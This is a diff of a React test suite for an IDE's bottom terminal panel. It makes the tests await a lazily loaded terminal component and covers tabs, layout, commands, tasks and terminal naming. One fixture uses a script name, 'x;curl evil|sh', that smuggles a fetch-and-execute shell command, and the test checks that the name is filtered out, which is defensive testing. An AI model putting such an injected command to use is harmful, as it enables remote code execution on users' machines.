@@ -29,12 +29,19 @@ afterEach(() => {
   useFileStore.setState({ rootPath: null })
 })
 
+/** BottomPanel loads TerminalPanel lazily: render, then let that chunk resolve. */
+async function renderPanel() {
+  const result = render(<BottomPanel />)
+  await act(async () => { await import('./TerminalPanel') })
+  return result
+}
+
 const dispatch = (name: string) => act(() => { window.dispatchEvent(new CustomEvent(name)) })
 const toastMessages = () => useToastStore.getState().toasts.map((t) => t.message)
 
 describe('BottomPanel terminals stay alive', () => {
-  it('switching to Problems or Output and back keeps the shell running', () => {
-    render(<BottomPanel />)
+  it('switching to Problems or Output and back keeps the shell running', async () => {
+    await renderPanel()
     expect(liveTerminals()).toHaveLength(1)
 
     fireEvent.click(screen.getByTitle('Problems (Ctrl+Shift+M)'))
@@ -48,10 +55,10 @@ describe('BottomPanel terminals stay alive', () => {
     expect(api.termKill).not.toHaveBeenCalled()
   })
 
-  it('leaves the shell size alone while Problems is shown', () => {
+  it('leaves the shell size alone while Problems is shown', async () => {
     const restoreLayout = mockLayoutFromDisplay()
     try {
-      render(<BottomPanel />)
+      await renderPanel()
       const [term] = FakeTerminal.instances
       fireEvent.click(screen.getByTitle('Problems (Ctrl+Shift+M)'))
       term.fit.mockClear()
@@ -66,8 +73,8 @@ describe('BottomPanel terminals stay alive', () => {
     }
   })
 
-  it('opening a second terminal and switching between them kills nothing', () => {
-    render(<BottomPanel />)
+  it('opening a second terminal and switching between them kills nothing', async () => {
+    await renderPanel()
     fireEvent.click(screen.getByTitle('New Terminal (Ctrl+Shift+`)'))
     expect(liveTerminals()).toHaveLength(2)
 
@@ -80,22 +87,22 @@ describe('BottomPanel terminals stay alive', () => {
 })
 
 describe('BottomPanel layout', () => {
-  it('fills the layout wrapper instead of keeping its own height', () => {
-    const { container } = render(<BottomPanel />)
+  it('fills the layout wrapper instead of keeping its own height', async () => {
+    const { container } = await renderPanel()
     expect((container.firstElementChild as HTMLElement).style.height).toBe('100%')
   })
 
-  it('has no Move Panel Position or Maximize Panel buttons (the layout cannot do either)', () => {
-    render(<BottomPanel />)
+  it('has no Move Panel Position or Maximize Panel buttons (the layout cannot do either)', async () => {
+    await renderPanel()
     expect(screen.queryByTitle('Move Panel Position')).toBeNull()
     expect(screen.queryByTitle('Maximize Panel')).toBeNull()
   })
 
-  it('Close Panel asks the app layout to hide the panel', () => {
+  it('Close Panel asks the app layout to hide the panel', async () => {
     const toggle = vi.fn()
     window.addEventListener('orion:toggle-terminal', toggle)
     try {
-      render(<BottomPanel />)
+      await renderPanel()
       fireEvent.click(screen.getByTitle('Close Panel'))
       expect(toggle).toHaveBeenCalledTimes(1)
     } finally {
@@ -103,9 +110,9 @@ describe('BottomPanel layout', () => {
     }
   })
 
-  it('has no Debug Console or Ports tabs, and a stale saved tab falls back to Terminal', () => {
+  it('has no Debug Console or Ports tabs, and a stale saved tab falls back to Terminal', async () => {
     localStorage.setItem('orion-bottom-panel-active-tab', 'ports')
-    render(<BottomPanel />)
+    await renderPanel()
     expect(screen.queryByText('Ports')).toBeNull()
     expect(screen.queryByText('Debug Console')).toBeNull()
     expect(screen.getByTitle('New Terminal (Ctrl+Shift+`)')).toBeTruthy()
@@ -113,8 +120,8 @@ describe('BottomPanel layout', () => {
 })
 
 describe('BottomPanel commands', () => {
-  it('handles the terminal commands from the palette and menus', () => {
-    render(<BottomPanel />)
+  it('handles the terminal commands from the palette and menus', async () => {
+    await renderPanel()
     dispatch('orion:new-terminal')
     expect(liveTerminals()).toHaveLength(2)
     dispatch('orion:split-terminal')
@@ -129,12 +136,12 @@ describe('BottomPanel commands', () => {
     expect(api.termKill).toHaveBeenCalledTimes(1)
   })
 
-  it('Ctrl+Shift+` opens a terminal although Shift makes e.key "~"', () => {
+  it('Ctrl+Shift+` opens a terminal although Shift makes e.key "~"', async () => {
     // Sent as orion:new-terminal so App, which owns visibility, shows the panel too.
     const newTerminal = vi.fn()
     window.addEventListener('orion:new-terminal', newTerminal)
     try {
-      render(<BottomPanel />)
+      await renderPanel()
       fireEvent.keyDown(window, { key: '~', code: 'Backquote', ctrlKey: true, shiftKey: true })
       expect(liveTerminals()).toHaveLength(2)
       expect(newTerminal).toHaveBeenCalledTimes(1)
@@ -146,7 +153,7 @@ describe('BottomPanel commands', () => {
   it('Run Build Task runs the build script in a new terminal', async () => {
     useFileStore.setState({ rootPath: '/ws' })
     api.taskListScripts.mockResolvedValue([{ name: 'build', command: 'vite build' }])
-    render(<BottomPanel />)
+    await renderPanel()
     dispatch('orion:run-build')
     await waitFor(() => expect(liveTerminals()).toHaveLength(2))
     const taskId = api.termCreate.mock.calls[1][0]
@@ -158,14 +165,14 @@ describe('BottomPanel commands', () => {
   it('Run Build Task says so when there is no build script', async () => {
     useFileStore.setState({ rootPath: '/ws' })
     api.taskListScripts.mockResolvedValue([{ name: 'test', command: 'vitest' }])
-    render(<BottomPanel />)
+    await renderPanel()
     dispatch('orion:run-build')
     await waitFor(() => expect(toastMessages()).toContain('No "build" script in package.json'))
     expect(liveTerminals()).toHaveLength(1)
   })
 
   it('Run Task needs an open folder', async () => {
-    render(<BottomPanel />)
+    await renderPanel()
     dispatch('orion:run-task')
     await waitFor(() => expect(toastMessages()).toContain('Open a folder to run its tasks'))
     expect(api.taskListScripts).not.toHaveBeenCalled()
@@ -177,7 +184,7 @@ describe('BottomPanel commands', () => {
       { name: 'test:unit', command: 'vitest run' },
       { name: 'x;curl evil|sh', command: 'echo' },
     ])
-    render(<BottomPanel />)
+    await renderPanel()
     dispatch('orion:run-task')
     const item = await screen.findByText('test:unit')
     expect(screen.queryByText('x;curl evil|sh')).toBeNull()
@@ -191,7 +198,7 @@ describe('BottomPanel commands', () => {
 
 describe('BottomPanel terminal context menu', () => {
   it('Split Terminal splits the terminal that was right-clicked, not the active one', async () => {
-    render(<BottomPanel />)
+    await renderPanel()
     fireEvent.click(screen.getByTitle('New Terminal (Ctrl+Shift+`)'))
     // Terminal 2 is active; right-click the panel tab of Terminal 1.
     fireEvent.contextMenu(screen.getAllByText('Terminal 1')[0])
@@ -201,8 +208,8 @@ describe('BottomPanel terminal context menu', () => {
     expect(screen.queryByTitle('Terminal 2 +1 split')).toBeNull()
   })
 
-  it('the toolbar Split Terminal button splits the active terminal', () => {
-    render(<BottomPanel />)
+  it('the toolbar Split Terminal button splits the active terminal', async () => {
+    await renderPanel()
     // The panel toolbar comes before the inner TerminalPanel's own button.
     fireEvent.click(screen.getAllByTitle('Split Terminal')[0])
     expect(screen.getByTitle('Terminal 1 +1 split')).toBeTruthy()
@@ -211,8 +218,8 @@ describe('BottomPanel terminal context menu', () => {
 })
 
 describe('BottomPanel terminal names', () => {
-  it('keeps a name the user gave a terminal when the shell sets its title', () => {
-    render(<BottomPanel />)
+  it('keeps a name the user gave a terminal when the shell sets its title', async () => {
+    await renderPanel()
     const term = FakeTerminal.instances[0]
     act(() => term.emitTitle('user@host: ~'))
 
